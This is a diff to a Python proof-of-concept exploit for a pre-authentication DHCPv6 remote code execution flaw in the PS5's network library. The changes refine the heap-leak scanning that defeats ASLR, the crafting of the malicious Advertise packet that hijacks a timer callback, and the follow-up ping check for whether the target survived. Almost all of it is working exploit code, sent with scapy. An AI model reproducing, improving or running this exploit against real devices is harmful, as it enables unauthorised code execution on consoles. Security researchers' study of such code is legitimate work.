@@ -25,7 +25,7 @@ Advertisements: pip install scapy
 
 Usage:
     Linux:   sudo python3 poc.py --iface eth0
-    Windows: python poc.py --ifindex 2 --target-ip 10.77.0.2
+    Windows: python poc.py --ifindex 2
 
 Then trigger "Test Internet Connection" on the PS5.
 
@@ -272,7 +272,12 @@ def get_interface_ipv6():
     return None
 
 
+_mac_cache = None
+
 def get_mac_address():
+    global _mac_cache
+    if _mac_cache is not None:
+        return _mac_cache
     if IS_WINDOWS:
         for query in [
             f'(Get-NetAdapter | Where-Object InterfaceIndex -eq {_ifindex}).MacAddress',
@@ -284,18 +289,21 @@ def get_mac_address():
                     capture_output=True, text=True, timeout=5)
                 mac_str = r.stdout.strip().replace('-', ':')
                 if mac_str and len(mac_str) >= 17:
-                    return bytes.fromhex(mac_str.replace(':', ''))
+                    _mac_cache = bytes.fromhex(mac_str.replace(':', ''))
+                    return _mac_cache
             except Exception:
                 continue
         import uuid
-        return uuid.getnode().to_bytes(6, 'big')
+        _mac_cache = uuid.getnode().to_bytes(6, 'big')
+        return _mac_cache
     else:
         try:
             with open(f'/sys/class/net/{_ifname}/address') as f:
-                return bytes.fromhex(f.read().strip().replace(':', ''))
+                _mac_cache = bytes.fromhex(f.read().strip().replace(':', ''))
         except FileNotFoundError:
             import uuid
-            return uuid.getnode().to_bytes(6, 'big')
+            _mac_cache = uuid.getnode().to_bytes(6, 'big')
+        return _mac_cache
 
 
 def create_socket():
@@ -424,8 +432,10 @@ def wait_msg(sock, types, timeout=30, ra_interval=0):
             next_ra = time.time() + ra_interval
 
         rem = deadline - time.time()
+        if rem <= 0:
+            break
         if IS_WINDOWS:
-            sock.settimeout(max(0.05, min(rem, 1.0)))
+            sock.settimeout(max(0.001, min(rem, 0.1)))
             try:
                 data, addr = sock.recvfrom(4096)
             except socket.timeout:
@@ -433,7 +443,7 @@ def wait_msg(sock, types, timeout=30, ra_interval=0):
             except OSError:
                 continue
         else:
-            ready, _, _ = select.select([sock], [], [], min(rem, 1.0))
+            ready, _, _ = select.select([sock], [], [], max(0.001, min(rem, 0.1)))
             if not ready:
                 continue
             try:
@@ -544,24 +554,45 @@ def derive_N(addr, pref, valid, fw):
 
     n_lo, n_hi = fw['n_range']
     align = fw['n_align']
-    ps, pe = fw['pool_start'], fw['pool_end']
+    ps = fw['pool_start']
+    pe = fw['pool_end']
+    std_hdr = fw['buf_hdr']
 
-    # The active receive slot can be the nominal header (buf_hdr) or an
-    # alternate slot 0x118 earlier/later.  Both its header and buffer move by
-    # the same delta, while the module base N stays n_align-aligned.
-    for slot_delta in (0, -0x118, 0x118):
-        cand = bk - (fw['buf_hdr'] + slot_delta)
-        if cand % align != 0 or not (n_lo <= cand <= n_hi):
+    # Scan all aligned buf_hdr offsets where both bk and fd land in the pool.
+    remainder = bk % align
+    candidates = []
+    for buf_hdr in range(remainder, pe, align):
+        if buf_hdr < ps:
             continue
-        fd_off = fd - cand
+        N = bk - buf_hdr
+        if not (n_lo <= N <= n_hi):
+            continue
+        fd_off = fd - N
         if ps <= fd_off <= pe:
-            vprint(f'  [LEAK] VALID: N=0x{cand:x}  slot_delta=0x{slot_delta:x}  '
-                   f'fd_off=0x{fd_off:x}')
-            return cand, slot_delta
+            before = buf_hdr < std_hdr
+            dist = abs(buf_hdr - std_hdr)
+            candidates.append((before, dist, N, fd_off, buf_hdr))
 
-    # Fallback for auto-IP/DHCPv4 pool shifts: the whole pool moves within the
-    # boot by pool_shift, while N remains n_align-aligned.
-    raw_N = bk - fw['buf_hdr']
+    if candidates:
+        candidates.sort()
+        for i, (bf, d, n, fo, bh) in enumerate(candidates):
+            tag = '*' if i == 0 else ' '
+            vprint(f'  [LEAK] {tag} candidate: N=0x{n:x}  buf_hdr=0x{bh:x}'
+                   f'  fd_off=0x{fo:x}  dist=0x{d:x}'
+                   f'{"  (before std)" if bf else ""}')
+        _, _, N, fd_off, buf_hdr = candidates[0]
+        if len(candidates) > 1:
+            print(f'  [LEAK] {len(candidates)} candidates — '
+                  f'picked buf_hdr=0x{buf_hdr:x} (dist=0x{candidates[0][1]:x})')
+        vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}'
+               f'  (buf_hdr=0x{buf_hdr:x})')
+        return N, buf_hdr
+
+    # Fallback for auto-IP/DHCPv4 pool shifts (14.00 native-GPU chain): the
+    # whole pool moves within the boot by pool_shift while N stays
+    # n_align-aligned. Report the effective header offset so callers keep
+    # actual_buf_hdr + 0x28 == buf_recv + pool_shift.
+    raw_N = bk - std_hdr
     pool_shift = raw_N % align
     cand = raw_N - pool_shift
     if n_lo <= cand <= n_hi:
@@ -569,19 +600,19 @@ def derive_N(addr, pref, valid, fw):
         if ps + pool_shift <= fd_off <= pe + pool_shift:
             vprint(f'  [LEAK] VALID: N=0x{cand:x}  pool_shift=0x{pool_shift:x}  '
                    f'fd_off=0x{fd_off:x}')
-            return cand, pool_shift
+            return cand, std_hdr + pool_shift
 
-    vprint(f'  [LEAK] REJECT: bk=0x{bk:x} fd=0x{fd:x} '
-           f'(no aligned slot/pool match)')
+    vprint(f'  [LEAK] REJECT: no candidate produced valid N '
+           f'(bk=0x{bk:x} fd=0x{fd:x})')
     return None, 0
 
 
 # ─── Exchange 2: Code Execution ───────────────────────────────────
 
-def craft_exploit(N, txid, cid, iaid, message, fw, pool_shift=0,
-                  direct_notif=False):
+def craft_exploit(N, actual_buf_hdr, txid, cid, iaid, message, fw,
+                  pool_shift=0, direct_notif=False):
     TMR6 = N + fw['timer_mgr']
-    BUF  = N + fw['buf_recv'] + pool_shift
+    BUF  = N + actual_buf_hdr + 0x28 + pool_shift
     DISP = N + fw['dispatcher']
     FUNC = N + fw['sendnotif']
     TIMER_CB = FUNC if direct_notif else DISP
@@ -698,8 +729,6 @@ def main():
                              f'available: {", ".join(FIRMWARE_OFFSETS)})')
     parser.add_argument('--message', default='DHCPv6 RCE - Pre-Auth Network Only',
                         help='Notification message to display on PS5 screen')
-    parser.add_argument('--target-ip', default='10.77.0.2',
-                        help='PS5 IPv4 address for ping checks')
     parser.add_argument('-v', '--verbose', action='store_true',
                         help='Verbose output: log every packet, RA send, '
                              'leak derivation, and timing')
@@ -734,12 +763,6 @@ def main():
     vprint(f'  [NET] Interface: {_ifname} (index={_ifindex})')
     vprint(f'  [NET] Link-local IPv6: {ll or "NONE — this may prevent DHCPv6 binding"}')
     vprint(f'  [NET] Firmware offsets: {", ".join(f"{k}=0x{v:x}" if isinstance(v, int) else f"{k}={v}" for k, v in fw.items())}')
-
-    alive = ping_alive(args.target_ip)
-    if not alive:
-        print(f'  [!] Cannot ping {args.target_ip} — is the PS5 on?')
-    else:
-        vprint(f'  [NET] PS5 at {args.target_ip} responds to ping')
 
     sock, ifidx = create_socket()
 
@@ -810,7 +833,7 @@ def main():
             send_pkt(sock, cycle_pkt, rs, ifidx)
             continue
 
-        N, pool_shift = derive_N(addr, pref, valid, fw)
+        N, actual_buf_hdr = derive_N(addr, pref, valid, fw)
         if N is None:
             print(f'[!] Leak rejected — sending short Reply to cycle heap state')
             vprint(f'  [HEAP] Replying with 1s lease to free/realloc PS5 buffers')
@@ -820,9 +843,10 @@ def main():
             continue
 
         print(f'[+] ASLR bypass: libSceNet base = 0x{N:x}')
-        if pool_shift:
-            print(f'[+] receive-slot/pool buf delta = {pool_shift:+#x} — '
-                  f'runtime BUF = 0x{N + fw["buf_recv"] + pool_shift:x}')
+        buf_delta = actual_buf_hdr - fw['buf_hdr']
+        if buf_delta:
+            print(f'[+] receive-slot/pool buf delta = {buf_delta:+#x} — '
+                  f'runtime BUF = 0x{N + actual_buf_hdr + 0x28:x}')
         reply_pkt = craft_short_reply(rt, ro.get(OPT_CLIENTID, b''),
                  extract_iaid(ro.get(OPT_IA_NA, b'')), lifetime=2)
         vprint(f'  [SEND] Short Reply ({len(reply_pkt)}B, lifetime=2s) to {rs}')
@@ -842,7 +866,7 @@ def main():
         return 1
 
     # ── Exchange 2: Code Execution ─────────────────────────────────
-    print(f'\n[*] Preparing exploit payload (N=0x{N:x})...')
+    print(f'\n[*] Preparing exploit payload (N=0x{N:x}, buf=N+0x{actual_buf_hdr + 0x28:x})...')
 
     for attempt in range(8):
         if attempt == 2:
@@ -861,28 +885,30 @@ def main():
         iaid = extract_iaid(opts.get(OPT_IA_NA, b''))
         print(f'[+] Got Solicit from {src}')
 
-        pkt = craft_exploit(N, txid, cid, iaid, args.message, fw, pool_shift,
+        pkt = craft_exploit(N, actual_buf_hdr, txid, cid, iaid,
+                            args.message, fw,
                             direct_notif=args.direct_notif)
         cb_label = ('sendnotif(direct)' if args.direct_notif else
                     f'dispatcher=N+0x{fw["dispatcher"]:x}')
         vprint(f'  [SEND] Exploit Advertise ({len(pkt)}B) to {src}')
         vprint(f'  [SEND] Payload targets: timer_mgr=N+0x{fw["timer_mgr"]:x}, '
                f'{cb_label}, sendnotif=N+0x{fw["sendnotif"]:x}, '
-               f'BUF=N+0x{fw["buf_recv"] + pool_shift:x}')
+               f'BUF=N+0x{actual_buf_hdr + 0x28:x}')
         send_pkt(sock, pkt, src, ifidx)
         print(f'[*] Exploit sent ({len(pkt)} bytes)')
 
         wait_msg(sock, [DHCP6_REQUEST], timeout=3)
 
         print(f'[*] Checking system stability...')
+        ping_target = f'{src.split("%")[0]}%{_ifname}'
         time.sleep(2)
-        alive = ping_alive(args.target_ip)
+        alive = ping_alive(ping_target)
         print(f'[*] System {"ALIVE" if alive else "DEAD"} at +2s')
 
         if alive:
             for t in [5, 10]:
                 time.sleep(3)
-                a = ping_alive(args.target_ip, timeout=1)
+                a = ping_alive(ping_target, timeout=1)
                 print(f'[*] System {"ALIVE" if a else "DEAD"} at +{t}s')
                 if not a:
                     break
